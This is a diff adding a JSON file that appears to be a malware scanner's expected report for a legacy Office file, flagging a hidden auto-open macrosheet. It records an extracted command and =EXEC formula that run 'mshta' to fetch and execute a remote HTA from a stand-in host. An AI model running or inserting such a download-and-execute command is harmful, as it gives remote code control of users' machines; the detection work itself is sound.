@@ -1,0 +1,23 @@
+{
+  "verdict": "malicious",
+  "risk_score": 100,
+  "status": "complete",
+  "format": "cfb",
+  "macros": "present",
+  "static_findings": [
+    "hidden_macrosheet",
+    "xlm_auto_open"
+  ],
+  "commands": [
+    "mshta http://example.org/a.hta"
+  ],
+  "decoded_payloads": [],
+  "artifacts": [],
+  "indicators": [
+    "command =EXEC(\"mshta http://example.org/a.hta\")",
+    "command mshta http://example.org/a.hta",
+    "domain example.org",
+    "url http://example.org/a.hta"
+  ],
+  "children": []
+}
